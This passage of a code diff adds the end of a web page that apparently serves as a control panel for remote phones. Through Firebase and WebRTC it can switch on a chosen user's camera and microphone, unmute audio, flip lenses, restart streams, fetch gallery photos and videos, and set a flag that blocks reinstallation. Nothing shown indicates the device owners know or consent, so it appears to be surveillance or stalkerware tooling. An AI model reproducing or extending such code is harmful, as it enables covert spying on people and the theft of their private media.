+          while (pendingGalleryCands.length > 0) galleryPc.addIceCandidate(pendingGalleryCands.shift()).catch(function() {});
+          return galleryPc.createAnswer();
+        })
+        .then(function(ans) {
+          return galleryPc.setLocalDescription(ans).then(function() {
+            return db.ref("webrtc_gallery_p2p/" + uid + "/sdpAnswer").set({ sdp: ans.sdp, type: "ANSWER" });
+          });
+        });
+    });
+
+    galleryCandRef = db.ref("webrtc_gallery_p2p/" + uid + "/broadcasterCandidates");
+    galleryCandRef.on("child_added", function(snap) {
+      var c = snap.val();
+      if (!c || !c.sdp) return;
+      var cand = new RTCIceCandidate({ candidate: c.sdp, sdpMLineIndex: Number(c.sdpMLineIndex || 0), sdpMid: String(c.sdpMid || "0") });
+      if (galleryPc && galleryPc.remoteDescription) galleryPc.addIceCandidate(cand).catch(function() {});
+      else pendingGalleryCands.push(cand);
+    });
+  }
+
+  function onP2PTimeout() {
+    var loader = document.getElementById("lbLoader");
+    if (loader && loader.style.display !== "none") {
+      loader.textContent = "⚠️ Strict Mobile NAT blocked STUN-only P2P. Use the Save/Send buttons below.";
+      document.getElementById("lbQualityBadge").textContent = "P2P Blocked by NAT";
+      document.getElementById("lbQualityBadge").style.color = "#ff8a80";
+    }
+  }
+
+  function handleGalleryDataMessage(ev) {
+    var loader = document.getElementById("lbLoader"), qualBadge = document.getElementById("lbQualityBadge");
+    if (typeof ev.data === "string") {
+      try {
+        var msg = JSON.parse(ev.data);
+        if (msg.type === "preview_start" || msg.type === "file_start") {
+          if (p2pTimeoutTimer) { clearTimeout(p2pTimeoutTimer); p2pTimeoutTimer = null; }
+          incomingPreview = { meta: msg, chunks: [], received: 0, total: Number(msg.totalBytes || msg.sizeBytes || 0) };
+          qualBadge.textContent = msg.qualityLabel || "Direct P2P";
+          loader.style.display = "block";
+          loader.textContent = "Loading " + (msg.qualityLabel || "Preview") + " (0%)...";
+        } else if ((msg.type === "preview_end" || msg.type === "file_end") && incomingPreview) {
+          var mime = incomingPreview.meta.mimeType || ((activePreviewItem && activePreviewItem.isVideo) ? "video/mp4" : "image/jpeg");
+          var blob = new Blob(incomingPreview.chunks, { type: mime });
+          if (previewBlobUrl) URL.revokeObjectURL(previewBlobUrl);
+          previewBlobUrl = URL.createObjectURL(blob);
+          loader.style.display = "none";
+          if (mime.indexOf("video") === 0 || (activePreviewItem && activePreviewItem.isVideo)) {
+            var vidEl = document.getElementById("lbVideo");
+            vidEl.src = previewBlobUrl; vidEl.style.display = "block"; vidEl.play().catch(function() {});
+          } else {
+            var imgEl = document.getElementById("lbImage");
+            imgEl.src = previewBlobUrl; imgEl.style.display = "block";
+          }
+          incomingPreview = null;
+        }
+      } catch (e) {}
+    } else if (ev.data instanceof ArrayBuffer && incomingPreview) {
+      incomingPreview.chunks.push(ev.data); incomingPreview.received += ev.data.byteLength;
+      var pct = incomingPreview.total ? Math.min(100, Math.round((incomingPreview.received / incomingPreview.total) * 100)) : 0;
+      loader.textContent = "Loading " + (incomingPreview.meta.qualityLabel || "Preview") + ": " + pct + "%";
+    }
+  }
+
+  /* ================== LIVE CAMERA STREAM (TURN) ================== */
+  function forceRestartRemoteStream() { if (selectedUid) connectToStream(selectedUid, true); }
+
+  function switchLensFacing() {
+    if (!selectedUid) return;
+    var cmds = ((streamsData[selectedUid] || {}).commands) || {};
+    var nextFacing = (cmds.lensFacing !== undefined ? Number(cmds.lensFacing) : 1) === 0 ? 1 : 0;
+    db.ref("webrtc_streams/" + selectedUid + "/commands/lensFacing").set(nextFacing);
+  }
+
+  function forcePlayVideo() {
+    var v = document.getElementById("remoteVideo");
+    if (v && v.srcObject) { v.muted = false; v.play().catch(function() { v.muted = true; v.play().catch(function() {}); }); }
+  }
+
+  function cleanupRtc() {
+    if (statsTimer) { clearInterval(statsTimer); statsTimer = null; }
+    if (activeOfferRef) { activeOfferRef.off(); activeOfferRef = null; }
+    if (activeCandidatesRef) { activeCandidatesRef.off(); activeCandidatesRef = null; }
+    if (pc) { try { pc.close(); } catch (e) {} pc = null; }
+    lastProcessedOfferSdp = null; pendingCandidates = [];
+    document.getElementById("remoteVideo").srcObject = null;
+    document.getElementById("rtcStats").textContent = "Data: 0 KB";
+  }
+
+  function connectToStream(uid, triggerRebuild) {
+    cleanupRtc();
+    setStatus("Requesting fresh stream...");
+    var cmdPayload = { cameraEnabled: true, audioEnabled: true, audioMuted: false };
+    if (triggerRebuild) cmdPayload.restartTrigger = Date.now();
+    db.ref("webrtc_streams/" + uid + "/commands").update(cmdPayload);
+    db.ref("webrtc_streams/" + uid + "/viewerCandidates").remove();
+    db.ref("webrtc_streams/" + uid + "/sdpAnswer").remove();
+
+    activeOfferRef = db.ref("webrtc_streams/" + uid + "/sdpOffer");
+    activeOfferRef.on("value", function(snap) {
+      var offer = snap.val();
+      if (!offer || !offer.sdp || offer.sdp === lastProcessedOfferSdp) return;
+      lastProcessedOfferSdp = offer.sdp;
+      setStatus("Offer received — connecting...");
+      if (pc) { try { pc.close(); } catch (e) {} }
+      pendingCandidates = [];
+
+      pc = new RTCPeerConnection({ iceServers: iceServersList });
+      pc.ontrack = function(event) {
+        var videoEl = document.getElementById("remoteVideo");
+        if (event.streams && event.streams[0]) videoEl.srcObject = event.streams[0];
+        else { if (!videoEl.srcObject) videoEl.srcObject = new MediaStream(); videoEl.srcObject.addTrack(event.track); }
+        forcePlayVideo(); setStatus("LIVE STREAMING");
+      };
+      pc.oniceconnectionstatechange = function() { if (pc) setStatus("WebRTC: " + pc.iceConnectionState); };
+      pc.onicecandidate = function(event) {
+        if (event.candidate) {
+          db.ref("webrtc_streams/" + uid + "/viewerCandidates").push({
+            sdp: event.candidate.candidate, sdpMLineIndex: event.candidate.sdpMLineIndex, sdpMid: event.candidate.sdpMid
+          });
+        }
+      };
+      pc.setRemoteDescription(new RTCSessionDescription({ type: (offer.type || "offer").toLowerCase(), sdp: offer.sdp }))
+        .then(function() {
+          while (pendingCandidates.length > 0) pc.addIceCandidate(pendingCandidates.shift()).catch(function() {});
+          return pc.createAnswer();
+        })
+        .then(function(ans) {
+          return pc.setLocalDescription(ans).then(function() {
+            return db.ref("webrtc_streams/" + uid + "/sdpAnswer").set({ sdp: ans.sdp, type: "ANSWER" });
+          });
+        });
+
+      if (statsTimer) clearInterval(statsTimer);
+      statsTimer = setInterval(function() {
+        if (!pc) return;
+        pc.getStats(null).then(function(stats) {
+          var vBytes = 0, aBytes = 0;
+          stats.forEach(function(r) {
+            if (r.type === "inbound-rtp" && r.kind === "video") vBytes += (r.bytesReceived || 0);
+            if (r.type === "inbound-rtp" && r.kind === "audio") aBytes += (r.bytesReceived || 0);
+          });
+          var statsEl = document.getElementById("rtcStats");
+          statsEl.textContent = (vBytes === 0 && aBytes === 0) ? "Waiting (0 KB)..." : ("V: " + Math.round(vBytes / 1024) + " KB | A: " + Math.round(aBytes / 1024) + " KB");
+          statsEl.style.color = (vBytes === 0 && aBytes === 0) ? "#ff8a80" : "#81c784";
+        }).catch(function() {});
+      }, 2000);
+    });
+
+    activeCandidatesRef = db.ref("webrtc_streams/" + uid + "/broadcasterCandidates");
+    activeCandidatesRef.on("child_added", function(snap) {
+      var c = snap.val();
+      if (!c || !c.sdp) return;
+      var candidate = new RTCIceCandidate({ candidate: c.sdp, sdpMLineIndex: Number(c.sdpMLineIndex || 0), sdpMid: String(c.sdpMid || "0") });
+      if (pc && pc.remoteDescription) pc.addIceCandidate(candidate).catch(function() {});
+      else pendingCandidates.push(candidate);
+    });
+  }
+
+  function toggleRemoteCommand(field) {
+    if (!selectedUid) return;
+    var current = !!((streamsData[selectedUid] || {}).commands || {})[field];
+    var updates = {}; updates[field] = !current;
+    if (field === "audioEnabled") updates.audioMuted = current;
+    if (field === "cameraEnabled" && !current) updates.restartTrigger = Date.now();
+    db.ref("webrtc_streams/" + selectedUid + "/commands").update(updates);
+  }
+
+  function toggleLocalMute() {
+    var videoEl = document.getElementById("remoteVideo");
+    videoEl.muted = !videoEl.muted;
+    document.getElementById("btnMuteLocal").textContent = videoEl.muted ? "Unmute" : "Mute";
+  }
+
+  function toggleForceReinstallBlock() {
+    if (!selectedUid) return;
+    var u = usersData[selectedUid] || {}, s = streamsData[selectedUid] || {};
+    var nextState = !(s.forceReinstallBlock || u.forceReinstallBlock);
+    db.ref("webrtc_streams/" + selectedUid + "/forceReinstallBlock").set(nextState);
+    db.ref("users/" + selectedUid + "/forceReinstallBlock").set(nextState);
+  }
+
+  function goFullscreen(videoId) {
+    var v = document.getElementById(videoId || "remoteVideo");
+    if (v && v.requestFullscreen) v.requestFullscreen();
+  }
+  function setStatus(msg) { document.getElementById("rtcStatus").textContent = msg; }
+  function escapeHtml(str) {
+    return String(str).replace(/[&<>"']/g, function(m) { return { "&":"&amp;", "<":"&lt;", ">":"&gt;", '"':"&quot;", "'":"&#39;" }[m]; });
+  }
+</script>
+</body>
+</html>
